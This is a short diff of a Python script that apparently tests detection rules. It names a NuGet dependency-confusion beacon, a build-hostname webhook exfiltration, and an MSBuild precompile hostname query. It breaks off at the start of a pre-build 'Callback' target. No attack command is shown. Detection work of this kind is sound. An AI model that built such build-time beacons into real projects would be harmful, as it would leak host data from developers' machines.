@@ -15,7 +15,7 @@ def main():
     repo = Path(__file__).resolve().parents[2]
     engine = str((repo / args.cleave).resolve())
     proven = 'micro-behaviors/communications/http/download/package::msbuild-precompile-hostname-query'
-    identity = 'objectives/supply-chain/impersonation/depconf::nuget-dependency-confusion-host-beacon'
+    identity = 'objectives/supply-chain/impersonation/depconf/beacon::nuget-dependency-confusion-host-beacon'
     disclosure = 'objectives/exfiltration/oob/endpoint::nuget-build-hostname-webhook-exfil'
     focus = {proven, identity, disclosure}
     target = '''<Project><Target Name="Callback" BeforeTargets="Build">
